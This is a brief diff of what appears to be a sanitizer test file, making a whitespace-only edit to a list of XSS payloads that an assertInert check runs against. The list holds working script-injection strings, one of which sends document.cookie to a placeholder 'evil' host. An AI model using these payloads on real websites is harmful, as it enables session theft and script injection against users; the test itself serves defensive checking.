@@ -15,7 +15,7 @@ const XSS_PAYLOADS = [
   '<iframe src="javascript:alert(1)"></iframe>',
   '<body onload=alert(1)>',
   '"><img src=x onerror=alert(1)>',
-  '<img src=x onerror="fetch(\'http://evil/'+ '\' +document.cookie)">',
+  '<img src=x onerror="fetch(\'http://evil/' + '\' +document.cookie)">',
 ]
 
 function assertInert(html: string) {
